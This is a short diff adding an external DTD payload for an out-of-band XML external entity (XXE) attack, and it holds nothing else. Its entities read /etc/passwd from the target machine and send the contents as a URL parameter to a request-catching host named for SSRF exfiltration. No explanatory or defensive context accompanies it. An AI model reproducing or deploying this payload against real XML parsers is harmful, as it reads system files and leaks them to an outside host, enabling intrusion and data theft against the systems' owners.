@@ -1,0 +1,3 @@
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'https://ssrfexfiltrate.requestcatcher.com/?d=%file;'>">
+%eval;
